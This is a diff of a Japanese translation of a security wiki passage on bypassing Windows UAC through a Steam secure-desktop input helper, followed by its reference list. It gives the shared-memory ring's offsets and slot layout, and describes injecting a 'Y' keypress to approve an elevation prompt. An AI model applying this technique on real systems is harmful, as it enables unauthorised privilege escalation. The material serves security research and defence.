-中整合性のユーザーが入力 IPC に書き込める場合、セキュアデスクトップのヘルパーによって UAC プロンプトが回避される可能性があります。報告された Steam の設計では、`IClientSecureDesktop::BStartStreaming` が `winsta0\winlogon` 上で SYSTEM として `secure_desktop_capture.exe` を起動します。ユーザーに `GENERIC_ALL` アクセスを許可して `Global\SecureDesktopInput_mem-IPCWrapper` を公開し、ヘルパーはリングのエントリを読み取って、セキュアデスクトップ上で `SendInput` を呼び出します。これは、UIAccess や `PromptOnSecureDesktop` の変更とは異なり、すでにセキュアデスクトップ上で動作しているプロセスが入力を転送します。クライアントがこのハンドラーに到達する方法については、[service IPC bootstrap](../windows-local-privilege-escalation/abusing-auto-updaters-and-ipc.md#shared-memory-bootstrap-into-privileged-service-ipc) を参照してください。 <sup>[[15]](#references)[[16]](#references)</sup>
+中整合性のユーザーが入力 IPC に書き込める場合、セキュアデスクトップのヘルパーによって UAC プロンプトが危険にさらされる可能性があります。報告された Steam の設計では、`IClientSecureDesktop::BStartStreaming` が `winsta0\winlogon` 上で SYSTEM として `secure_desktop_capture.exe` を起動します。これは、ユーザーに `GENERIC_ALL` アクセスを許可する `Global\SecureDesktopInput_mem-IPCWrapper` を公開します。ヘルパーはリングのエントリーを読み取り、セキュアデスクトップ上で `SendInput` を呼び出します。これは UIAccess や `PromptOnSecureDesktop` の変更とは異なり、すでにそのデスクトップ上で実行されているプロセスが入力を転送します。クライアントがこのハンドラーに到達する仕組みについては、[サービス IPC のブートストラップ](../windows-local-privilege-escalation/abusing-auto-updaters-and-ipc.md#shared-memory-bootstrap-into-privileged-service-ipc)を参照してください。 <sup>[[15]](#references)[[16]](#references)</sup>
 
-このリングには、173 バイトのスロットが 128 個あります。書き込みカウンターと読み取りカウンターはそれぞれ `0x414` と `0x418` にあり、スロット `N` は `0x41c + 173*N` にあります。スロットの先頭バイトを `0`（平文）に設定し、その直後に Windows の `INPUT`（40 バイト）をコピーしてから、書き込みカウンターを進めます。同意プロンプトが表示されている中整合性の管理者ユーザーの場合、昇格を要求する実行ファイルを起動した後にキーボードの `Y` キーのキー押下とキー解放を送ると、肯定側の UAC コントロールを有効にできます。ただし、標準ユーザー向けの資格情報プロンプトには応答できません。**同意ゲートは依然として重要です**。ヘルパーが入力を転送するのは、ユーザーが現在の 90 日間の認可期間に対して `InputEnabled` プロンプトを承認した後だけです。読み書き可能なマッピングがあるだけでは、入力がプロンプトに届く証明にはなりません。制御されたテストの前後で読み取りカウンターを比較してください。 <sup>[[15]](#references)[[16]](#references)</sup>
+リングには、173 バイトのスロットが 128 個あります。書き込みカウンターと読み取りカウンターはそれぞれ `0x414` と `0x418` にあり、スロット `N` は `0x41c + 173*N` にあります。スロットの先頭バイトを `0` に設定して平文を指定し、その直後に Windows の 40 バイトの `INPUT` をコピーしてから、書き込みカウンターを進めます。同意プロンプトが表示された中整合性の管理者の場合、昇格を要求する実行ファイルを起動した後、キーボードの `Y` キーの押下・解放によって UAC の肯定ボタンを操作できます。ただし、標準ユーザーの資格情報を求めるプロンプトには応答できません。**同意ゲートは引き続き重要です**。ヘルパーが入力を転送するのは、現在の 90 日間の認可期間についてユーザーが `InputEnabled` プロンプトを承認した後に限られます。読み書き可能なマッピングがあるだけでは、入力がプロンプトに届くことの証明にはなりません。制御されたテストの前後で読み取りカウンターを比較してください。<sup>[[15]](#references)[[16]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
-- [1] [LOLBAS: Iscsicpl.exe](https://lolbas-project.github.io/lolbas/Binaries/Iscsicpl/)
-- [2] [Microsoft Docs – ユーザー アカウント制御の動作](https://learn.microsoft.com/windows/security/identity-protection/user-account-control/how-user-account-control-works)
-- [3] [UACME – UAC bypass techniques collection](https://github.com/hfiref0x/UACME)
-- [4] [WinPwnage – UAC bypass compatibility scanner and launcher](https://github.com/rootm0s/WinPwnage)
+- [1] [LOLBAS：Iscsicpl.exe](https://lolbas-project.github.io/lolbas/Binaries/Iscsicpl/)
+- [2] [Microsoft Docs – ユーザー アカウント制御のしくみ](https://learn.microsoft.com/windows/security/identity-protection/user-account-control/how-user-account-control-works)
+- [3] [UACME – UAC バイパス手法集](https://github.com/hfiref0x/UACME)
+- [4] [WinPwnage – UAC バイパス互換性スキャナーおよびランチャー](https://github.com/rootm0s/WinPwnage)
 - [5] [Checkpoint Research – KONNI、AI を採用して PowerShell バックドアを生成](https://research.checkpoint.com/2026/konni-targets-developers-with-ai-malware/)
-- [6] [Check Point Research – Operation TrueChaos: 東南アジアの政府機関を標的とした 0-Day Exploitation](https://research.checkpoint.com/2026/operation-truechaos-0-day-exploitation-against-southeast-asian-government-targets/)
-- [7] [Project Zero – Windows Administrator Protection の回避](https://projectzero.google/2026/26/windows-administrator-protection.html)
-- [8] [Sigma / Detection.FYI – SilentCleanup タスクを使用した UAC の回避](https://detection.fyi/sigmahq/sigma/windows/registry/registry_set/registry_set_bypass_uac_using_silentcleanup_task/)
-- [9] [R41N3RZUF477 – UnifiedConsent、TabTip、Narrator の Always Notify 回避](https://github.com/hfiref0x/UACME/issues/173)
-- [10] [Microsoft Learn – Administrator protection](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/administrator-protection/)
-- [11] [Google Project Zero – .NET からローカル Windows RPC サーバーを呼び出す](https://projectzero.google/2019/12/calling-local-windows-rpc-servers-from.html)
-- [12] [Kaspersky Securelist – HoneyMyte、CoolClient に署名済み Windows カーネルルートキットを追加](https://securelist.com/honeymyte-coolclient-driver-rootkit/121028)
-- [13] [Group-IB – KGB RAT: スパイ、窃取、脅迫を目的に構築された完全に検出不能な Windows トロイの木馬](https://www.group-ib.com/blog/kgb-rat-windows-fud-trojan/)
+- [6] [Check Point Research – Operation TrueChaos：東南アジア政府機関を標的としたゼロデイ攻撃](https://research.checkpoint.com/2026/operation-truechaos-0-day-exploitation-against-southeast-asian-government-targets/)
+- [7] [Project Zero – Windows Administrator Protection のバイパス](https://projectzero.google/2026/26/windows-administrator-protection.html)
+- [8] [Sigma / Detection.FYI – SilentCleanup タスクを使用した UAC のバイパス](https://detection.fyi/sigmahq/sigma/windows/registry/registry_set/registry_set_bypass_uac_using_silentcleanup_task/)
+- [9] [R41N3RZUF477 – UnifiedConsent、TabTip、Narrator の「常に通知」バイパス](https://github.com/hfiref0x/UACME/issues/173)
+- [10] [Microsoft Learn – 管理者保護](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/administrator-protection/)
+- [11] [Google Project Zero – .NETからローカルWindows RPCサーバーを呼び出す](https://projectzero.google/2019/12/calling-local-windows-rpc-servers-from.html)
+- [12] [Kaspersky Securelist – HoneyMyte、署名済みWindowsカーネルルートキットでCoolClientを強化](https://securelist.com/honeymyte-coolclient-driver-rootkit/121028)
+- [13] [Group-IB – KGB RAT：スパイ、窃取、恐怖をもたらすために作られた、完全に検出不能なWindowsトロイの木馬](https://www.group-ib.com/blog/kgb-rat-windows-fud-trojan/)
 - [14] [LOLBAS – ComputerDefaults.exe](https://lolbas-project.github.io/lolbas/Binaries/ComputerDefaults/)
-- [15] [Atredis – Valve を回す](https://atredis.com/blog/2026/10/28/turning-the-valve)
-- [16] [Atredis – Turning the Valve の PoC](https://github.com/atredispartners/proof-of-concept/tree/main/turning-the-valve/code)
+- [15] [Atredis – バルブを回す](https://atredis.com/blog/2026/10/28/turning-the-valve)
+- [16] [Atredis – Turning the ValveのPoC](https://github.com/atredispartners/proof-of-concept/tree/main/turning-the-valve/code)
